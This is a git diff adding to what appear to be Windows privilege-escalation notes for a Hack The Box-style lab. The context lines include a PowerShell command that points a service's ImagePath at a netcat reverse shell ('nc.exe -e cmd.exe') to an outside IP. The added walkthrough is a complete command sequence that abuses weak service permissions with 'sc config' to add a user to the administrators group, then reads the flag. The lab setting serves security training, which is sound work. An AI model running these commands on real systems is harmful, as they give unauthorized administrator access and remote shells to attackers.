@@ -90,3 +90,33 @@ accesschk.exe /accepteula "mrb3n" -kvuqsw hklm\System\CurrentControlSet\services
 # Powershell
 Set-ItemProperty -Path HKLM:\SYSTEM\CurrentControlSet\Services\ModelManagerService -Name "ImagePath" -Value "C:\Users\john\Downloads\nc.exe -e cmd.exe 10.10.10.205 443"
 Get-CimInstance Win32_StartupCommand | select Name, command, Location, User |fl
+```
+
+### Walkthrough
+```cmd
+# 1. RDP connect and enumerate services
+.\SharpUp.exe audit
+
+# 2. Check for weak service permissions
+accesschk.exe /accepteula -quvcw [SERVICE_NAME]
+
+# 3. Identify exploitable service (e.g., WindscribeService)
+sc config WindscribeService binpath="cmd /c net localgroup administrators htb-student /add"
+
+# 4. Execute privilege escalation
+sc stop WindscribeService
+sc start WindscribeService
+
+# 5. Verify admin access
+net localgroup administrators
+
+# 6. Access flag as administrator
+type C:\Users\Administrator\Desktop\WeakPerms\flag.txt
+
+# 7. Clean up (optional)
+sc config WindscribeService binpath="[ORIGINAL_PATH]"
+net localgroup administrators htb-student /delete
+
+Start-Process powershell -Verb RunAs
+Get-Content "C:\Users\Administrator\Desktop\WeakPerms\flag.txt"
+```
